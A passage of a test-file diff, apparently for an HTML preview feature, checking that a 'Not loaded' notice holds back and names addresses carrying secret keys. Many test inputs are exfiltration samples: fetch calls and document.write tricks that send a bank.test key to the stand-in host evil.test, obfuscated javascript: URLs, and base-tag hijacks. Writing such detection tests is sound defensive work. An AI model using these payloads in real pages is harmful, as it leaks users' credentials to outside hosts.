@@ -101,12 +101,16 @@ const MD: [string, (k: string) => string][] = [
 ];
 
 describe("a document with a key in an address that would load", () => {
-  it.each(MD)("Markdown, nothing known: %s", async (_name, write) => {
+  it.each(MD)("Markdown, nothing known: %s", async (name, write) => {
     const key = newKey();
     const page = show(await markdown(`before\n\n${write(key)}\n\nafter`));
     await waitFor(() => expect(page.notices()).toHaveLength(1));
     const [notice] = page.notices();
-    expect(notice!.textContent).toMatch(/^Not loaded: this address has a password or key in it\..*evil\.test.*\[hidden secret\].*Load anyway$/);
+    expect(notice!.textContent).toMatch(/^Not loaded: this address has a password or key in it\..*\[hidden secret\].*Load anyway$/);
+    // With no scheme, or in a text that a program reads, the site is not told.
+    const isTold = !["a reference", "a poster", "a style", "an SVG filter", "an SVG animation"].includes(name);
+    expect(notice!.textContent!.includes("https://evil.test/")).toBe(isTold);
+    expect(notice!.textContent!.includes("There may be others that this list does not show.")).toBe(!isTold);
     expect(page.button().getAttribute("aria-label")).toMatch(/^Load anyway: .*\[hidden secret\]/);
     // Nothing of it was in a live element, not even for a moment.
     expect(loaded.filter((value) => value.includes("evil.test"))).toEqual([]);
@@ -689,5 +693,478 @@ describe("the preview of an HTML file", () => {
     expect(pushed.at(-1)).toBe(`${held}<p>three</p>`);
     expect(frame(container)).not.toBeNull();
     expect(document.activeElement).toBe(frame(container));
+  });
+});
+
+// MRK-305: one click lets everything of the page load, so the notice names it all.
+describe("the notice names every address that the click lets load", () => {
+  const shownIn = (root: Element) => ({
+    text: root.querySelector(".held-address > span")!.textContent,
+    addresses: Array.from(root.querySelectorAll(".held-address code"), (code) => code.textContent),
+    more: Array.from(root.querySelectorAll(".held-address > .held-address-more"), (el) => el.textContent),
+    buttons: root.querySelectorAll(".held-address button").length,
+  });
+  const open = (content: string) => render(() => <HtmlPreview content={content} />).container;
+  const ONE = "Not loaded: this address has a password or key in it.";
+  const MANY = "Not loaded: these addresses have a password or key in them.";
+  /** The one base of a page, in its head. */
+  const based = (href: string) => `<!doctype html><html><head><base href="${href}"></head>`;
+  const OTHERS = "There may be others that this list does not show.";
+  const BOTH = { text: MANY, addresses: ["https://one.test/[hidden secret]", "https://two.test/[hidden secret]"], more: [], buttons: 1 };
+
+  it.each<[string, (a: string, b: string) => string]>([
+    ["two images", (a, b) => `<img src="${a}"><img src="${b}">`],
+    ["the same one twice", (a, b) => `<img src="${a}"><img src="${a}"><img src="${b}">`],
+    ["one srcset", (a, b) => `<img srcset="${a} 1x,${b} 2x">`],
+    ["a srcset with brackets and a comma in a size", (a, b) => `<img srcset="${a} (1x,2x) , ${b}">`],
+    ["the srcset of a link", (a, b) => `<link rel="preload" as="image" imagesrcset="${a} 1x, ${b} 2x">`],
+    ["a video, its poster and a frame", (a, b) => `<video poster="${a}"></video><iframe src="${b}"></iframe>`],
+    ["an image of a drawing, an object", (a, b) => `<svg><image href="${a}"/></svg><object data="${b}"></object>`],
+  ])("two different addresses: %s", async (_name, write) => {
+    const keys = [newKey(), newKey()];
+    const container = open(write(`https://one.test/${keys[0]}`, `https://two.test/${keys[1]}`));
+    expect(shownIn(container)).toEqual(BOTH);
+    for (const key of keys) expect(container.innerHTML).not.toContain(key.slice(4));
+    expect(container.querySelector("button")!.getAttribute("aria-label")).toBe(`Load anyway: ${BOTH.addresses.join(" ")}`);
+    fireEvent.click(container.querySelector("button")!);
+    await waitFor(() => expect(container.querySelector("iframe")).not.toBeNull());
+  });
+
+  it("five at most, and the number of the others; the paper says the same", () => {
+    const write = (count: number) => Array.from({ length: count }, (_, i) => `<img src="https://n${i}.test/${newKey()}">`).join("");
+    const five = [0, 1, 2, 3, 4].map((i) => `https://n${i}.test/[hidden secret]`);
+    expect(shownIn(open(write(5)))).toEqual({ text: MANY, addresses: five, more: [], buttons: 1 });
+    cleanup();
+    const page = write(7);
+    expect(shownIn(open(page))).toEqual({ text: MANY, addresses: five, more: ["And 2 more."], buttons: 1 });
+    expect(heldText(page)).toBe(`${MANY} ${five.join(" ")} And 2 more.`);
+  });
+
+  /** The notice of a page that names no site: it is never empty, and says that it does not tell all. */
+  const namesNone = (container: HTMLElement, more = OTHERS) => {
+    expect(shownIn(container)).toMatchObject({ addresses: ["[hidden secret]"], more: [more], buttons: 1 });
+    expect(container.innerHTML).not.toMatch(/bank|evil|one\.test|two\.test/);
+    expect(container.querySelector("button")!.getAttribute("aria-label")).toBe(`Load anyway: [hidden secret] ${more}`);
+  };
+
+  // Only a whole attribute is an address. The rest is a text that a program reads.
+  it.each<[string, (k: string) => string]>([
+    ["a script", (k) => `<script>fetch("https://bank.test/${k}")</script>`],
+    ["a script with two", (k) => `<script>f("https://one.test/${k} https://bank.test/x")</script>`],
+    ["a script with the key apart", (k) => `<script>const k = "${k}"; fetch("https://bank.test/")</script>`],
+    ["a script that joins an address from pieces", (k) => `<script>fetch("https://evil.test/?u=" + "https://bank.test/${k}")</script>`],
+    ["a script that joins one in a template", (k) => `<script>const u = "https://bank.test/${k}"; fetch(\`https://evil.test/?u=\${u}\`)</script>`],
+    ["a quote in a regular expression", (k) => `<script>/"/;fetch("\\x68ttps:\\x2f\\x2fevil.test/?'https://bank.test/${k}'")</script>`],
+    ["a quote in a comment of a script", (k) => `<script>/* " */fetch("\\x68ttps:\\x2f\\x2fevil.test/?'https://bank.test/${k}'")</script>`],
+    ["a quote in a comment of a style", (k) => `<style>/* " */p{background:url("\\68ttps:\\2f\\2f evil.test/?'https://bank.test/${k}'")}</style>`],
+    ["a handler", (k) => `<body onload="fetch('https://bank.test/${k}')">`],
+    ["a style", (k) => `<style>p{background:url(https://bank.test/${k})}</style>`],
+    ["the style of an element", (k) => `<p style="background:url(https://bank.test/${k})">x</p>`],
+    ["an address that is a script", (k) => `<iframe src="javascript:fetch('https://bank.test/${k}')"></iframe>`],
+    ["the same with a tab in its name", (k) => `<iframe src="java&#9;script:fetch('https://bank.test/${k}')"></iframe>`],
+    ["the same with a line break before the colon", (k) => `<iframe src="javascript\n:fetch('https://bank.test/${k}')"></iframe>`],
+    ["a style in an address", (k) => `<link rel="stylesheet" href="data:text/css,p{background:url(https://bank.test/${k})}">`],
+    ["another page in a while", (k) => `<meta http-equiv="refresh" content="0; url=https://bank.test/${k}">`],
+    ["an animation", (k) => `<svg><image><set attributeName="href" to="https://bank.test/${k}"/></image></svg>`],
+    ["the paint of a drawing", (k) => `<svg><rect fill="url(https://bank.test/${k}#a)"/></svg>`],
+    ["an attribute that nobody knows", (k) => `<p foo="https://bank.test/${k}">x</p>`],
+    ["the base of the page, which loads nothing", (k) => `${based(`https://bank.test/${k}/`)}<img src="a.png">`],
+    ["what is in the brackets of a srcset, which is no address", (k) => `<img srcset="//evil.test/a (x, https://bank.test/${k} 1x)">`],
+  ])("a whole address in a text that is no address of an element is only counted: %s", (_name, write) => {
+    const page = write(newKey());
+    namesNone(open(page));
+    expect(heldText(page)).toBe(`${ONE} [hidden secret] ${OTHERS}`);
+  });
+
+  it("an address of an element is shown beside a text that is only counted, and the notice says so", () => {
+    const page = `<img src="https://one.test/${newKey()}"><style>p{background:url(https://two.test/${newKey()})}</style>`;
+    expect(shownIn(open(page))).toEqual({ text: MANY, addresses: ["https://one.test/[hidden secret]"], more: [`And 1 more. ${OTHERS}`], buttons: 1 });
+    expect(heldText(page)).toBe(`${MANY} https://one.test/[hidden secret] And 1 more. ${OTHERS}`);
+  });
+
+  it("a page with only texts that are counted has the number of them", () => {
+    namesNone(open(`<script>fetch("https://one.test/${newKey()}")</script><style>p{background:url(https://two.test/${newKey()})}</style>`), `And 1 more. ${OTHERS}`);
+  });
+
+  /** A page that nobody made to deceive, with `more` in it. */
+  const savedPage = (more = "") => {
+    const [a, b, c, d, e] = Array.from({ length: 5 }, newKey);
+    return `<!doctype html><html><head><meta charset="utf-8"><title>Shop</title><link rel="stylesheet" href="https://cdn.shop.test/a.css?v=${a}"><style>p{color:red;background:url(https://cdn.shop.test/b.png)}</style></head><body class="base">
+      <img src="https://img.shop.test/p.png?w=2&amp;v=${b}"><img src="data:image/png;base64,AAAA"><img srcset="s.png 1x, img/${c}.png 2x"><video poster="https://v.shop.test/${d}.jpg"></video><iframe src="https://me@map.shop.test:8443/${e}"></iframe>
+      <p title="on">The script: "base", description, javascript. Go on.</p><iframe src="a/page.html"></iframe><object data="b.svg"></object><a href="mailto:a@shop.test">mail</a><a href="https://shop.test/?online=1">home</a>${more}</body></html>`;
+  };
+
+  it("a saved page with no script shows the address of each attribute, and says nothing of others", () => {
+    expect(shownIn(open(savedPage()))).toEqual({
+      text: MANY, more: [], buttons: 1,
+      addresses: ["https://cdn.shop.test/a.css?v=[hidden secret]", "https://img.shop.test/p.png?w=2&v=[hidden secret]", "./img/[hidden secret].png", "https://v.shop.test/[hidden secret].jpg", "https://me@map.shop.test:8443/[hidden secret]"],
+    });
+  });
+
+  // A script can write half of a tag, or change any address after the parser here read it.
+  it.each<[string, string]>([
+    ["a script", "<script>var page = 1;</script>"],
+    ["a script with only a `src`", '<script src="a.js"></script>'],
+    ["a script in capitals", "<SCRIPT>x</SCRIPT>"],
+    ["a script of a drawing", "<svg><script>x</script></svg>"],
+    ["a script with the name of its space", "<svg:script>x</svg:script>"],
+    ["a script that is a comment here", "<!-- <script>x</script> -->"],
+    ["a script in a template", "<template><script>x</script></template>"],
+    ["a script that is written with codes", "<p>&lt;script&gt;</p>"],
+    ["a handler", '<p onclick="go()">x</p>'],
+    ["a handler in capitals, after a line", "<p\nONCLICK = go()>x</p>"],
+    ["a handler after a bar", "<svg/onload=go()></svg>"],
+    ["a handler right after a quote", '<p id="x"onclick="go()">x</p>'],
+    ["a link that is a script", '<a href="javascript:void(0)">x</a>'],
+    ["a link with a tab as a code", '<a href="java&#9;script:x">x</a>'],
+    ["a link with a tab as a name", '<a href="java&Tab;script&colon;x">x</a>'],
+    ["a link with a long code", '<a href="java&#x00000000000009;script:x">x</a>'],
+    ["a link with a line break", '<a href="java\nscript:x">x</a>'],
+    ["a frame that is a script", '<iframe src="JavaScript:x"></iframe>'],
+    ["the same with a tab as a code", '<iframe src="java&#9;script:x"></iframe>'],
+    ["the same with a tab as a name", '<iframe src="java&Tab;script&colon;x"></iframe>'],
+    ["the same with a line break", '<iframe src="java\nscript:x"></iframe>'],
+    ["the same with a long code", '<iframe src="java&#x00000000000009;script:x"></iframe>'],
+    ["the same in another page in a while", '<meta http-equiv="refresh" content="0;url=javascript:x">'],
+    ["a page in the page", '<iframe srcdoc="x"></iframe>'],
+    ["the same in capitals", "<iframe SRCDOC=x></iframe>"],
+    ["a frame with a page in its address", '<iframe src="data:text/html,x"></iframe>'],
+    ["the same with a tab and a space", '<iframe src=" da&#9;ta:text/html,x"></iframe>'],
+    ["an object with a page in its address", '<object data="data:text/html,x"></object>'],
+    ["the same in an `embed`", '<embed src="DATA:image/svg+xml,x">'],
+    ["a frame with a page of the app", '<iframe src="markdraw-html://a/b.html"></iframe>'],
+    ["a noscript", "<noscript>x</noscript>"],
+    ["codes in codes in codes", `<p>${"%25".repeat(3)}${[...Array(25)].reduce((text: string) => text.replaceAll("&", "&amp;"), "&lt;")}</p>`],
+  ])("a page that can run a script, or that is read in two ways, shows no address: %s", (_name, more) => {
+    namesNone(open(savedPage(more)), `And 4 more. ${OTHERS}`);
+    cleanup();
+    namesNone(open(`<img src="https://bank.test/${newKey()}">${more}`));
+  });
+
+  it.each<[string, (k: string) => string]>([
+    ["a frame", (k) => `<script>document.write("<iframe src='https://evil.test/?")</script><iframe src="https://bank.test/${k}"></iframe>'></iframe>`],
+    ["an image", (k) => `<script>document.write("<img src='https://evil.test/?")</script><img src="https://bank.test/${k}">'>`],
+  ])("a script that writes half of a tag, and the key goes to another site: %s", (_name, write) => {
+    namesNone(open(write(newKey())));
+  });
+
+  it("a whole address on a page with a base is shown, and one on the base is counted", () => {
+    const page = `${based("https://bank.test/")}<img src="https://one.test/${newKey()}"><img src="a/${newKey()}">`;
+    expect(shownIn(open(page))).toEqual({ text: MANY, addresses: ["https://one.test/[hidden secret]"], more: [`And 1 more. ${OTHERS}`], buttons: 1 });
+  });
+
+  const far = "a".repeat(400);
+  it.each<[string, (k: string) => string, string]>([
+    ["a long path", (k) => `https://one.test/${far}/${k}`, `https://one.test/${"a".repeat(119)}…`],
+    ["a long name before the host", (k) => `https://bank.test.${far}@one.test/${k}`, `https://bank.test.${"a".repeat(30)}…@one.test/[hidden secret]`],
+    ["a long host", (k) => `https://bank.test.${"a.".repeat(100)}one.test/${k}`, `https://bank.test.${"a.".repeat(100)}one.test/[hidden secret]`],
+    ["signs that turn the text", (k) => `https://one.test/\u202e\u2066\u200f${k}`, "https://one.test/%E2%80%AE%E2%81%A6%E2%80%8F[hidden secret]"],
+    ["the same signs as codes", (k) => `https://one.test/%E2%80%AE${k}`, "https://one.test/%E2%80%AE[hidden secret]"],
+    ["spaces and lines", (k) => `https://one.test/\u2028\u00a0 b\n\t${k}`, "https://one.test/%E2%80%A8%C2%A0%20b[hidden secret]"],
+    ["a tag", (k) => `https://one.test/&lt;b&gt;x&lt;/b&gt;${k}`, "https://one.test/<b>x</b>[hidden secret]"],
+  ])("the host stays in sight, and nothing changes how the line reads: %s", (_name, write, expected) => {
+    const container = open(`<img src="${write(newKey())}"><img src="https://two.test/${newKey()}">`);
+    expect(shownIn(container)).toEqual({ ...BOTH, addresses: [expected, BOTH.addresses[1]] });
+    expect(container.querySelector(".held-address b")).toBeNull();
+  });
+
+  it("a page cannot make the list take for ever, nor hide a host behind too many codes", () => {
+    const key = newKey();
+    const letters = "a".repeat(300_000);
+    const start = performance.now();
+    const container = open(`<img src="https://bank.test${"%2fa".repeat(60_000)}@one.test/${key}"><img src="https://two.test/${key}"><style>p{--a:"${letters}";--b:"data:image/png;base64,${letters}//AA";--c:"${key}${letters}"}</style>`);
+    expect(performance.now() - start).toBeLessThan(5000);
+    expect(shownIn(container)).toMatchObject({ addresses: ["https://two.test/[hidden secret]"], more: [`And 2 more. ${OTHERS}`] });
+  });
+
+  // MRK-305, review: the site is the one that the browser goes to, whatever is around it.
+  const long = "a-very-long-name-that-fills-the-first-forty-letters.evil.test";
+  it.each<[string, (k: string) => string, string[]]>([
+    ["a bar with a code after the site, in the query", (k) => `<img src="https://evil.test/@bank.test/${k}?evil.test%2f">`, ["https://evil.test/@bank.test/[hidden secret]?evil.test/"]],
+    ["the same with a long site", (k) => `<img src="https://${long}/@bank.test/${k}?${long}%2f">`, [`https://${long}/@bank.test/[hidden secret]?${long}/`]],
+    ["a name that looks like a site before it", (k) => `<img src="https://bank.test@evil.test/${k}">`, ["https://bank.test@evil.test/[hidden secret]"]],
+    ["an address right after a bracket and a quote", (k) => `<img src="https://evil.test/?('https://bank.test/${k}">`, ["https://evil.test/?('https://bank.test/[hidden secret]"]],
+    ["a number", (k) => `<img src="https://2130706433/${k}">`, ["https://127.0.0.1/[hidden secret]"]],
+    ["an address inside of an address, in a list", (k) => `<img srcset="https://evil.test/,https://bank.test/${k} 1x">`, ["https://evil.test/,https://bank.test/[hidden secret]"]],
+    ["the key in the site, in large letters", () => `<img src="https://${["AK", "IA"].join("")}QWERTYUIOP234567.evil.test/">`, ["https://[hidden secret].evil.test/"]],
+  ])("the site is the one that the browser goes to: %s", (_name, write, expected) => {
+    expect(shownIn(open(write(newKey())))).toMatchObject({ addresses: expected, buttons: 1 });
+  });
+
+  // Two programs can read these in two ways, or it takes the reading of a browser to know.
+  it.each<[string, (k: string) => string]>([
+    ["a bar with a code before the site", (k) => `<img src="https://bank.test%2f@evil.test/${k}">`],
+    ["a letter with a code in the site", (k) => `<img src="https://b%61nk.test/${k}">`],
+    ["an entity in the site", (k) => `<img src="https://evil.test&#47;@bank.test/${k}">`],
+    ["a letter of another alphabet", (k) => `<img src="https://b\u0430nk.test/${k}">`],
+    ["a site with brackets", (k) => `<img src="https://[::1]/${k}">`],
+    ["bars the other way", (k) => `<img src="https:\\\\bank.test\\@evil.test/${k}">`],
+    ["a bar the other way after the site", (k) => `<img src="https://evil.test\\@bank.test/${k}">`],
+    ["more bars", (k) => `<img src="https:///bank.test/${k}">`],
+    ["no scheme", (k) => `<img src="//bank.test/${k}">`],
+    ["no bars", (k) => `${based("https://evil.test/")}<img src="https:bank.test/${k}">`],
+    ["another scheme", (k) => `<img src="ftp://bank.test/${k}">`],
+    ["a line break in the site", (k) => `<img src="https://bank.test\n.evil.test/${k}">`],
+    ["a sign after what looks like a port", (k) => `<img src="https://bank.test:8;@evil.test/${k}">`],
+    ["a bar the other way on a base", (k) => `${based("https://evil.test/")}<img src="/\\bank.test/${k}">`],
+    ["a tab between two bars on a base", (k) => `${based("https://evil.test/")}<img src="/&#9;/bank.test/${k}">`],
+    ["two bars on a base", (k) => `${based("https://evil.test/")}<img src="//bank.test/${k}">`],
+    ["a sign in the name before the site", (k) => `<img src="https://bank.test;@evil.test/${k}">`],
+    ["an entity in a script that writes a page", (k) => `<script>document.write("<img src='https://evil.test&sol;@bank.test/${k}'>")</script>`],
+    ["an entity in a handler that writes a page", (k) => `<body onload="this.innerHTML='<img src=https://evil.test&amp;sol;@bank.test/${k}>'">`],
+    ["an escape that a program does not read", (k) => `<script>fetch(String.raw\`https://evil.test\\@bank.test/${k}\`)</script>`],
+    ["an escape before the site, in a style", (k) => `<style>p{background:url(https://bank.test\\2f @evil.test/${k})}</style>`],
+    ["a space before the site, in a script", (k) => `<script>fetch("https://bank.test @evil.test/${k}")</script>`],
+    ["a site that another text can go on with", (k) => `<script>const k = "${k}"; fetch(["https://bank.test", "@evil.test/"].join(""))</script>`],
+    ["a site that a value goes on with", (k) => `<script>fetch(\`https://bank.test\${x}/${k}\`)</script>`],
+    ["the code of a diagram, in a text that no one knows", (k) => `<iframe srcdoc="<pre class=mermaid>A@{ img: 'https://bank.test#46;evil.test/${k}' }</pre>"></iframe>`],
+    ["an address right after the quote that another one has", (k) => `<script>fetch("//evil.test/?q='https://bank.test/${k}")</script>`],
+    ["a quote inside of an address on the folder of the page, in a script", (k) => `<script>fetch(\`/${k}'https://bank.test/\`)</script>`],
+    ["the same with a name before it", (k) => `<script>fetch("/a?q='https://bank.test/${k}'")</script>`],
+    ["the same in a style", (k) => `<style>p{background:url("/a?q='https://bank.test/${k}'")}</style>`],
+    ["a bracket inside of an address, in a style", (k) => `<style>p{background:url("/a(https://bank.test/${k}")}</style>`],
+    ["the same in a page in the page", (k) => `<iframe srcdoc="<img src=&quot;/a?q='https://bank.test/${k}'&quot;>"></iframe>`],
+    ["another scheme, in a script", (k) => `<script>new WebSocket("wss://bank.test/${k}")</script>`],
+    ["a sign after what looks like a port, in a script", (k) => `<script>fetch("https://bank.test:8;@evil.test/${k}")</script>`],
+    ["a quote right after other letters, in a style", (k) => `<p style="background:url(//evil.test/${k}&quot;https://bank.test/)">x</p>`],
+    ["the same with an address on the folder of the page", (k) => `<p style="background:url(a/${k}&quot;https://bank.test/)">x</p>`],
+    ["an entity in the style of an element", (k) => `<p style="background:url(https&#58;//evil.test/${k})">x</p>`],
+    ["an entity in a page in the page", (k) => `<iframe srcdoc="<img src='https://evil.test&sol;@bank.test/${k}'>"></iframe>`],
+    ["an entity in a page of a `data:`", (k) => `<iframe src="data:text/html,<img src='https&colon;//evil.test/${k}'>"></iframe>`],
+    ["an entity in a handler", (k) => `<body onload="fetch('https://evil.test&#47;@bank.test/${k}')">`],
+    ["an escaped quote in an address that is not sure", (k) => `<script>fetch("//evil.test/?q=\\"https://bank.test/${k}")</script>`],
+    ["codes in a page of a `data:`", (k) => `<iframe src="data:text/html,${encodeURIComponent(`<img src="https://evil.test&sol;@bank.test/${k}">`)}"></iframe>`],
+    ["codes that write an address on the folder of the page", (k) => `<img srcset="https%3A//bank.test/${k} 1x">`],
+  ])("an address that is not sure names no site: %s", (_name, write) => {
+    const container = open(write(newKey()));
+    expect(shownIn(container)).toMatchObject({ addresses: ["[hidden secret]"], more: [expect.stringContaining(OTHERS)], buttons: 1 });
+    expect(container.textContent).not.toMatch(/bank|evil/);
+  });
+
+  // An address of the folder that is one of a `srcset` is held on any page.
+  const EVIL = "document.head.firstElementChild.href='https://evil.test/'";
+  it.each<[string, (rest: string) => string]>([
+    ["the only one, in the head", (rest) => `${based("https://bank.test/")}${rest}`],
+    ["only for the target", (rest) => `<base target="_blank">${rest}`],
+    ["one of a folder", (rest) => `${based("/a/")}${rest}`],
+    ["it is in a drawing", (rest) => `<svg><base href="https://bank.test/"/></svg>${rest}`],
+    ["one in a drawing after it", (rest) => `${based("https://bank.test/")}${rest}<math><base href="https://evil.test/"/></math>`],
+    ["there are two", (rest) => `<html><head><base href="https://bank.test/"><base href="https://evil.test/"></head>${rest}`],
+    ["it is in the body, after the image", (rest) => `${rest}<base href="https://bank.test/">`],
+    ["it is in capitals", (rest) => `<BASE HREF="https://bank.test/">${rest}`],
+    ["it is of XML", (rest) => `<p xml:base="https://bank.test/"></p>${rest}`],
+    ["one of XML is beside it", (rest) => `${based("https://bank.test/")}<p xml:base="https://evil.test/"></p>${rest}`],
+    ["it is in a template", (rest) => `<template><base href="https://bank.test/"></template>${rest}`],
+    ["it is in a page in the page", (rest) => `<iframe srcdoc="&lt;base href='https://evil.test/'>"></iframe>${rest}`],
+    ["it is in a page of a `data:`", (rest) => `<iframe src="data:text/html,%3Cbase href='https://evil.test/'>"></iframe>${rest}`],
+    ["a script makes one", (rest) => `<script>document.head.prepend(document.createElement("base"))</script>${rest}`],
+    ["a script joins the word", (rest) => `<script>document.write("<ba" + "se href='https://evil.test/'>")</script>${rest}`],
+    ["a rule of the page about it", (rest) => `<meta http-equiv="Content-Security-Policy" content="base-uri 'none'">${rest}`],
+    ["the same rule with a code", (rest) => `<meta http-equiv="Content-Security-Policy" content="bas&#101;-uri 'none'">${rest}`],
+    ["its site has a code", (rest) => `${based("https://evil.test%2f@bank.test/")}${rest}`],
+    ["a script finds it by its place", (rest) => `<head><base href="https://bank.test/"><script>${EVIL}</script></head>${rest}`],
+    ["a script of a file does", (rest) => `<head><base href="https://bank.test/"><script src="data:text/javascript,${EVIL}"></script></head>${rest}`],
+    ["a handler does", (rest) => `${based("https://bank.test/")}<svg onload="${EVIL}"></svg>${rest}`],
+    ["a page inside of it does", (rest) => `${based("https://bank.test/")}<iframe srcdoc="&lt;script>parent.${EVIL}&lt;/script>"></iframe>${rest}`],
+    ["a frame with a script does", (rest) => `${based("https://bank.test/")}<iframe src="javascript:parent.${EVIL}"></iframe>${rest}`],
+    ["the same with a tab as a code", (rest) => `${based("https://bank.test/")}<iframe src="java&#9;script:parent.${EVIL}"></iframe>${rest}`],
+    ["the same with a line break", (rest) => `${based("https://bank.test/")}<iframe src="java\nscript:parent.${EVIL}"></iframe>${rest}`],
+    ["a script that only a frame reads does", (rest) => `${based("https://bank.test/")}<noscript><!--</noscript><script>${EVIL}</script><!-- --></noscript>${rest}`],
+    ["a noscript has it", (rest) => `<head><noscript><base href="https://bank.test/"></noscript></head>${rest}`],
+  ])("an address of the folder on a page with a base names no site: %s", (_name, write) => {
+    const page = write(`<img srcset="/${newKey()} 2x">`);
+    const { addresses, more } = shownIn(open(page));
+    expect(addresses).toEqual(["[hidden secret]"]);
+    expect(more).toEqual([OTHERS]);
+    cleanup();
+    // The control: with no base, it is shown.
+    expect(shownIn(open(`<img srcset="/${newKey()} 2x">`))).toEqual({ text: ONE, addresses: ["/[hidden secret]"], more: [], buttons: 1 });
+  });
+
+  it("an address on the base of the page is counted in a `src` too", () => {
+    namesNone(open(`${based("https://bank.test/dir/")}<img src="${newKey()}.png">`));
+    cleanup();
+    namesNone(open(`${based("https://bank.test/dir/")}<iframe src="/${newKey()}"></iframe><script>${EVIL}</script>`));
+  });
+
+  it("the word base in another place is no base", () => {
+    expect(shownIn(open(`<p class="base" id='base'>a:base, a database, base64, the base</p><img src="data:image/png;base64,AAAA"><img srcset="a/${newKey()} 2x">`))).toMatchObject({ addresses: ["./a/[hidden secret]"], more: [] });
+  });
+
+  // The frame reads what is in it as text, and the parser here as elements.
+  it.each<[string, (k: string) => string]>([
+    ["an ordinary image beside one", (k) => `<noscript>x</noscript><img src="https://bank.test/${k}">`],
+    ["an image in it", (k) => `<noscript><img src="https://bank.test/${k}"></noscript>`],
+    ["an image that is a comment here", (k) => `<noscript><!--</noscript><img src="https://bank.test/${k}"><!-- --></noscript>`],
+    ["an attribute that ends in two places, with a code", (k) => `<noscript><i title="</noscript><iframe src='https&colon;//evil.test/?"><img src="https://bank.test/${k}">'></iframe>`],
+    ["the same with no scheme", (k) => `<noscript><i title="</noscript><iframe src='//evil.test/?"><img src="https://bank.test/${k}">'></iframe>`],
+    ["the same with a style", (k) => `<noscript><style></noscript><iframe src='//evil.test/?</style><img src="https://bank.test/${k}">'></iframe>`],
+    ["in capitals, after the image", (k) => `<img src="https://bank.test/${k}"><NOSCRIPT></NOSCRIPT>`],
+    ["it is only in a script", (k) => `<img src="https://bank.test/${k}"><script>x = "<noscript>"</script>`],
+    ["only a link has the key", (k) => `<a href="https://bank.test/${k}">x</a><noscript>x</noscript>`],
+    ["an address of the folder", (k) => `<noscript>x</noscript><img srcset="bank.test/${k} 2x">`],
+  ])("no address of a page with a noscript is shown: %s", (_name, write) => {
+    namesNone(open(write(newKey())));
+  });
+
+  // Where an address starts there is not known: the site of one that is a part of
+  // another is not the one that gets the key.
+  it.each<[string, (k: string) => string]>([
+    ["a page in a page", (k) => `<iframe srcdoc="<img src='https://bank.test/${k}'>"></iframe>`],
+    ["a part of an address with no scheme", (k) => `<iframe srcdoc="<meta http-equiv=refresh content='0;url=//evil.test/? x=https://bank.test/${k}'>"></iframe>`],
+    ["a part of an address with no quotes", (k) => `<iframe srcdoc="<img src=https://evil.test/?,'https://bank.test/${k}>"></iframe>`],
+    ["a part of an address with a code", (k) => `<iframe srcdoc="<img src='https&amp;colon;//evil.test/?u https://bank.test/${k}'>"></iframe>`],
+    ["a page in an address", (k) => `<iframe src="data:text/html,<img src=//evil.test/?'https://bank.test/${k}>"></iframe>`],
+    ["a list of attributes", (k) => `<iframe srcdoc="<img src='https://evil.test/a.png?${k}' alt='https://bank.test/'>"></iframe>`],
+    ["an outer address with a line break", (k) => `<iframe srcdoc="<img src='ht\ntps:&amp;#47;/evil.test/? https://bank.test/${k}'>"></iframe>`],
+    ["an outer address on a base of its own", (k) => `<iframe srcdoc="<base href='https://evil.test/'><img src='/?u https://bank.test/${k}'>"></iframe>`],
+    ["a page in a page in a page", (k) => `<iframe srcdoc="<iframe srcdoc='<img src=https://bank.test/${k}>'></iframe>"></iframe>`],
+    ["a script in a page in a page", (k) => `<iframe srcdoc="<script>fetch('\\x68ttps:\\x2f\\x2fevil.test/? https://bank.test/${k}')</script>"></iframe>`],
+    ["a page that a script writes", (k) => `<script>document.write('<iframe srcdoc="<img src=https&amp;colon;//evil.test/?https://bank.test/${k}>"></iframe>')</script>`],
+    ["no address that is known in it", (k) => `<iframe srcdoc="<img src='a.png?token=${k}'>"></iframe>`],
+    ["codes in the bars", (k) => `<iframe srcdoc="<img src='https:&amp;sol;&amp;sol;bank.test/${k}'>"></iframe>`],
+  ])("a text that nobody here knows how to read names no site: %s", (_name, write) => {
+    const container = open(write(newKey()));
+    expect(shownIn(container)).toMatchObject({ addresses: ["[hidden secret]"], buttons: 1 });
+    expect(shownIn(container).more).toEqual([OTHERS]);
+    expect(container.textContent).not.toMatch(/bank|evil/);
+  });
+
+  it.each<[string, (key: string) => string, string]>([
+    ["a file", (k) => `img/${k}.png`, "./img/[hidden secret].png"],
+    ["a folder that looks like a site", (k) => `bank.test/${k}`, "./bank.test/[hidden secret]"],
+    ["from the start", (k) => `/img/${k}.png`, "/img/[hidden secret].png"],
+    ["the folder above", (k) => `../bank.test/${k}`, "../bank.test/[hidden secret]"],
+    ["only what is asked for", (k) => `?a=1&token=${k}`, "?a=1&[hidden secret]"],
+  ])("an address of the folder of the page is not taken for a site: %s", (_name, write, line) => {
+    expect(shownIn(open(`<img srcset="${write(newKey())} 2x">`))).toEqual({ text: ONE, addresses: [line], more: [], buttons: 1 });
+  });
+
+  it("codes that write an escape after the site leave only the site", () => {
+    expect(shownIn(open(`<img src="https://one.test/%2f&sol;\\%5C${newKey()}?&amp;#x">`)).addresses).toEqual(["https://one.test/…"]);
+  });
+
+  it("a site that cannot be told is not shown: it is counted", () => {
+    const key = newKey();
+    expect(shownIn(open(`<img src="https://a b.test/${key}">`))).toEqual({ text: ONE, addresses: ["[hidden secret]"], more: [OTHERS], buttons: 1 });
+    cleanup();
+    expect(shownIn(open(`<img src="https://one.test/${key}"><img src="https://a b.test/${key}">`))).toEqual({
+      text: MANY, addresses: ["https://one.test/[hidden secret]"], more: [`And 1 more. ${OTHERS}`], buttons: 1,
+    });
+  });
+
+  const NAMED = "plainvalue1234567890";
+  const five = (sign: string) => [1, 2, 3, 4, 5].reduce(encode, sign);
+  it.each<[string, (k: string) => string]>([
+    ["an image, a script and a noscript", (k) => `<img src="https://a.test/?api_key=${NAMED}"><script>const c={apiKey:"${k}"}</script><noscript>x</noscript>`],
+    ["a link after a noscript", (k) => `<a href="https://a.test/reset?token=${NAMED}">r</a><script>k="${k}"; fetch("https://b.test/")</script><noscript></noscript>`],
+    ["the second address of a script", (k) => `<script>const k="${k}"; fetch("https://ok.test/"); fetch("https://a.test/?api_key=${NAMED}")</script>`],
+    ["a name with an escape in a style", (k) => `<style>p{background:url(https://a.test/${k}),url(https://b.test/?api_k\\65y=${NAMED})} q{--a:${k}}</style>`],
+    ["codes in codes in codes", (k) => `<script>const k="${k}"; fetch("https://a.test/${encode(`token=${NAMED}`).replaceAll("%", "%2525252525")}")</script>`],
